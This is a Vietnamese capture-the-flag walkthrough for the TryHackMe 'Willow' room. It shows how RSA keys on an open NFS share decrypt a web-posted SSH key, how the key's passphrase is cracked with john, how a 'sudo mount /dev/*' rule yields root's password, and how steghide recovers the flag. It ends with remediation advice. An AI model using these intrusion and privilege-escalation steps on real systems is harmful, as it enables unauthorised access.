@@ -1,0 +1,130 @@
+---
+title: 'Willow'
+description: "Ciphertext RSA số trên một trang web được giải mã bằng keypair bỏ lại trên một NFS export mở để khôi phục một SSH key; passphrase crack được, và một luật sudo 'mount /dev/*' cộng một thiết bị hidden_backup chứa mật khẩu root cho root (flag steg trong user.jpg)."
+date: 2026-03-18
+platform: tryhackme
+room: 'Willow'
+roomUrl: 'https://tryhackme.com/room/willow'
+difficulty: medium
+tags:
+  - 'web'
+  - 'nfs'
+  - 'crypto'
+  - 'steganography'
+  - 'password-cracking'
+  - 'privesc'
+  - 'linux'
+vulnClasses:
+  - 'world-readable secret file'
+  - 'weak credentials'
+  - 'insecure sudo configuration'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải phòng "Willow" trên TryHackMe — một câu đố crypto-và-NFS. Trang web là một ciphertext RSA số khổng lồ của SSH key của Willow; keypair tương ứng nằm trên một NFS export mở, nên ta giải mã key, crack passphrase, và đăng nhập. Một luật_ _`sudo mount /dev/_`* *cộng một thiết bị* *`hidden*backup`\* \_chứa mật khẩu root cho ta root — mà flag của nó ẩn bằng steganography bên trong ảnh user.*
+
+> Willow là một challenge huấn luyện hợp pháp trên TryHackMe; mọi thao tác ở đây đều thực hiện trên mục tiêu luyện tập được cấp phép. SSH passphrase và mật khẩu tài khoản khôi phục được hiển thị dưới dạng `<redacted>`, và flag dưới dạng `THM{<redacted>}` — có thật trên máy, giấu đi ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+“Recovery Page” trên cổng 80 là một **ciphertext RSA số** khổng lồ của SSH key của Willow → một **NFS** export mở `/var/failsafe` chứa `rsa_keys` với **keypair riêng** **`(d, n)`** → một script Python ngắn (`chr(c**d % n)`) giải ciphertext thành một **RSA PEM mã hoá** → `ssh2john` + `john` crack **passphrase** của key → SSH vào với tư cách **willow** (thuật toán `ssh-rsa` cũ) → `sudo -l` cho phép **`/bin/mount /dev/*`**, và `/dev/hidden_backup` là một thiết bị chứa `creds.txt` với **mật khẩu root** → mount nó, `su` lên root → **root flag thật ẩn bằng steg trong** **`user.jpg`**, trích bằng `steghide` với mật khẩu root.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+```
+
+`nmap` cho thấy một SSH cũ, một web “Recovery Page”, và NFS:
+
+```text
+22/tcp   open  ssh      OpenSSH 6.7p1 Debian   # legacy (ssh-rsa/dss)
+80/tcp   open  http     Apache 2.4.10          # "Recovery Page"
+111/tcp  open  rpcbind
+2049/tcp open  nfs
+```
+
+Trang web là một bức tường số — một ciphertext RSA số của SSH private key của ai đó.
+
+### **Lỗ hổng**
+
+Crypto cố ý yếu và, tệ hơn, **key material riêng bị phơi bày trên một NFS export mở**. Một khi đọc được keypair riêng, blob web “mã hoá” bị giải tầm thường. Privesc là một luật sudo mount nguy hiểm.
+
+<Callout type="insight">
+
+Cả nửa đầu sụp đổ vì **RSA private key bị bỏ lại trên một NFS share nặc danh** (`/var/failsafe/rsa_keys` → `(d, n)`). RSA số kiểu textbook chỉ an toàn bằng tính bí mật của key; có `(d, n)` trong tay, giải mã từng số là `c**d % n`. Rồi `sudo mount /dev/*` cho willow mount _bất kỳ_ thiết bị nào — gồm một `/dev/hidden_backup` đặt tên tiện lợi chứa mật khẩu cleartext của root.
+
+</Callout>
+
+### **Bước 1 — keypair NFS → giải mã SSH key → crack passphrase**
+
+```text
+sudo mount -t nfs $IP:/var/failsafe /mnt/willow
+cat /mnt/willow/rsa_keys   # Private Key Pair: (d, n)
+# save the web page's numbers to encoded.txt, then decrypt:
+python3 rsaDecoded.py encoded.txt <d> <n> > rsakey   # -> encrypted RSA PEM
+ssh2john rsakey > rsa.hash && john --wordlist=rockyou.txt rsa.hash   # passphrase: <redacted>
+```
+
+### **Bước 2 — SSH thành willow**
+
+Box cũ, nên ép thuật toán cũ:
+
+```text
+ssh -i rsakey willow@$IP -o PubkeyAcceptedAlgorithms=+ssh-rsa -o HostKeyAlgorithms=+ssh-rsa
+# passphrase: <redacted>  ->  willow@willow-tree
+# user.jpg is in willow's home (keep it — the root flag hides inside)
+```
+
+### **Bước 3 — sudo mount một thiết bị ẩn → root**
+
+```text
+willow@willow-tree:~$ sudo -l
+# (ALL : ALL) NOPASSWD: /bin/mount /dev/*
+willow@willow-tree:/dev$ ls | grep hidden   # hidden_backup
+willow@willow-tree:/mnt$ sudo /bin/mount /dev/hidden_backup /mnt/creds/
+willow@willow-tree:/mnt/creds$ cat creds.txt
+# root:<redacted>   willow:<redacted>
+willow@willow-tree:~$ su     # root's password -> root shell
+```
+
+`/root/root.txt` là một trò troll (“I gave you the flag already”). Root flag thật ẩn bằng steg trong `user.jpg`, với mật khẩu root là passphrase:
+
+```text
+steghide extract -sf user.jpg   # passphrase = root's password
+cat root.txt   # THM{<redacted>}
+```
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 \~9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`). Một NFS export nặc danh làm lộ RSA private key “bảo vệ” một SSH key đăng trên web, nên một kẻ tấn công chưa xác thực giải mã nó, crack một passphrase yếu, và đăng nhập. Một luật `sudo mount /dev/*` sau đó mount một thiết bị chứa mật khẩu cleartext của root, cho root đầy đủ — xâm phạm hoàn toàn host.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+- **Không bao giờ phơi bày private key trên NFS** (hay bất kỳ đâu); giới hạn export cho host tin cậy với `root_squash` và quyền tối thiểu, và đừng đăng key material lên một trang web.
+- **Không dùng RSA số textbook** hay lưu mật khẩu cleartext trên một thiết bị mount được.
+- **Siết** **`sudo mount`\*\***.\*_ `mount /dev/_` cho một user mount filesystem tuỳ ý (và do kẻ tấn công dàn); giới hạn vào thiết bị/option cụ thể hoặc gỡ nó.
+- **Ép một passphrase key mạnh** để một key bị lộ không dùng được ngay.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Tính bí mật của key là tất cả với RSA.** `(d, n)` riêng trên NFS khiến “mã hoá” vô nghĩa.
+- **`sudo mount /dev/*`** **là một privesc.** Mount một thiết bị do kẻ tấn công chọn hoặc chứa bí mật là gần root.
+- **Đọc các flag troll.** `root.txt` trỏ ngược về ảnh trước đó — flag ẩn bằng steg từ đầu.
+
+Willow là một chuỗi crypto-tới-root gọn gàng dựng trên một key bị lộ và một luật mount lỏng lẻo. Cảm ơn đã đọc.
